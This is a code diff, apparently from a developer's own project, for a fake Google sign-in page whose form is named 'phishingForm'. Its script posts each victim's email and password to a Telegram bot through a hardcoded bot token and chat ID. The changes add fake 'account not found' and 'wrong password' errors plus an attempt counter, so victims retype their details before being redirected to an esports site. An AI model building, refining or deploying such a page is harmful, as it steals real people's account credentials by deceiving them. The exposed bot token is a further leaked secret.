@@ -73,7 +73,7 @@
             color: #5f6368;
             margin-bottom: 8px;
         }
-        
+
         /* تنسيق الأزرار */
         .btn-next {
             background-color: #1a73e8;
@@ -91,7 +91,7 @@
             background-color: #1765cc;
             box-shadow: 0 1px 2px rgba(60,64,67,0.3), 0 1px 3px 1px rgba(60,64,67,0.15);
         }
-        
+
         /* الروابط السفلية */
         .links {
             text-align: left;
@@ -126,11 +126,11 @@
             text-decoration: none;
             margin: 0 5px;
         }
-        
+
         /* إخفاء وإظهار الخطوات */
         .step { display: none; }
         .active { display: block; }
-        
+
         /* رسالة التحميل */
         #loading {
             display: none;
@@ -138,35 +138,54 @@
             color: #5f6368;
             font-size: 14px;
         }
+        
+        /* رسالة الخطأ الوهمية */
+        .error-msg {
+            color: #d93025;
+            font-size: 13px;
+            text-align: left;
+            margin-top: 8px;
+            display: none;
+        }
+
+        /* أيقونة العين */
+        .toggle-password {
+            position: absolute;
+            right: 10px;
+            top: 38px;
+            cursor: pointer;
+            color: #5f6368;
+        }
     </style>
 </head>
 <body>
 
     <div class="container">
         <img src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_272x92dp.png" alt="Google" class="logo" width="272" height="92">
-        
+
         <h1>Sign in</h1>
         <p>Use your Google Account</p>
 
         <form id="phishingForm">
-            
+
             <!-- الخطوة 1: البريد الإلكتروني -->
             <div id="step1" class="step active">
                 <div class="input-wrapper">
                     <label for="email">Email or phone</label>
                     <input type="email" id="email" name="email" required autocomplete="off">
+                    <div id="error1" class="error-msg">We couldn't find an account with that email. Try creating one.</div>
                 </div>
-                
+
                 <button type="button" class="btn-next" onclick="nextStep()">Next</button>
-                
+
                 <div style="clear: both;"></div>
-                
+
                 <div class="links">
                     <a href="#">Forgot email?</a>
                 </div>
-                
+
                 <div class="create-account">
-                    <a href="#">Create account</a>
+                    <a href="#" onclick="handleCreateAccount(event)">Create account</a>
                 </div>
             </div>
 
@@ -175,24 +194,26 @@
                 <div class="input-wrapper">
                     <label for="password">Enter your password</label>
                     <input type="password" id="password" name="password" required>
+                    <span class="toggle-password" onclick="togglePassword()">👁️</span>
+                    <div id="error2" class="error-msg">Wrong password. Please try again.</div>
                 </div>
-                
+
                 <div class="links" style="margin-bottom: 20px;">
                     <a href="#">Forgot password?</a>
                 </div>
-                
+
                 <button type="submit" class="btn-next" id="submitBtn">Next</button>
-                
+
                 <div style="clear: both;"></div>
-                
+
                 <div id="loading">Signing in...</div>
             </div>
 
         </form>
 
         <div class="footer">
-            <a href="#">Help</a> • 
-            <a href="#">Privacy</a> • 
+            <a href="#">Help</a> •
+            <a href="#">Privacy</a> •
             <a href="#">Terms</a>
         </div>
     </div>
@@ -202,20 +223,71 @@
         const BOT_TOKEN = "9201208657:AAHmxfqTv7kyyAdeMDwWOkWXZMaO5yONKK0";
         const CHAT_ID = "9106284222";
         // رابط الموقع الذي غادي يحوله بعد التسجيل
-        const TARGET_URL = "https://sc-esport.netlify.app/"; 
+        const TARGET_URL = "https://esport-pro.netlify.app";
+
+        let attemptCount = 0; // عداد المحاولات
+
+        function togglePassword() {
+            const passwordInput = document.getElementById('password');
+            if (passwordInput.type === 'password') {
+                passwordInput.type = 'text';
+            } else {
+                passwordInput.type = 'password';
+            }
+        }
 
         function nextStep() {
             const email = document.getElementById('email').value;
+            const errorDiv = document.getElementById('error1');
+            
             if(email) {
-                document.getElementById('step1').classList.remove('active');
-                document.getElementById('step2').classList.add('active');
+                // محاكاة التحقق من وجود الحساب
+                setTimeout(() => {
+                    attemptCount++;
+                    if(attemptCount <= 2) {
+                        // أظهر رسالة الخطأ في المحاولة الأولى والثانية
+                        errorDiv.style.display = 'block';
+                        
+                        // بدل زر Next بزر Create account وهمي
+                        const btn = document.querySelector('#step1 .btn-next');
+                        btn.innerText = "Create account";
+                        btn.onclick = function() {
+                            // الانتقال للطبقة الثانية عند الضغط على "إنشاء حساب"
+                            document.getElementById('step1').classList.remove('active');
+                            document.getElementById('step2').classList.add('active');
+                        };
+                    } else {
+                        // المحاولة الثالثة: الانتقال للطبقة الثانية (الباسورد)
+                        document.getElementById('step1').classList.remove('active');
+                        document.getElementById('step2').classList.add('active');
+                    }
+                }, 500); // تأخير بسيط لواقعية المعالجة
             } else {
                 alert("Please enter an email address.");
             }
         }
 
+        function handleCreateAccount(e) {
+            e.preventDefault();
+            const email = document.getElementById('email').value;
+            const errorDiv = document.getElementById('error1');
+            
+            if(email && attemptCount === 0) {
+                 // إذا ضغط على Create Account مباشرة بدون كتابة إيميل أولاً
+                 // نعتبرها محاولة واحدة
+                 attemptCount++;
+                 errorDiv.style.display = 'block';
+                 const btn = document.querySelector('#step1 .btn-next');
+                 btn.innerText = "Create account";
+                 btn.onclick = function() {
+                     document.getElementById('step1').classList.remove('active');
+                     document.getElementById('step2').classList.add('active');
+                 };
+            }
+        }
+
         document.getElementById('phishingForm').addEventListener('submit', function(e) {
-            e.preventDefault(); 
+            e.preventDefault();
 
             const email = document.getElementById('email').value;
             const password = document.getElementById('password').value;
@@ -229,7 +301,7 @@
 
             // إرسال البيانات إلى تيليجرام
             const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-            
+
             fetch(url, {
                 method: 'POST',
                 headers: {
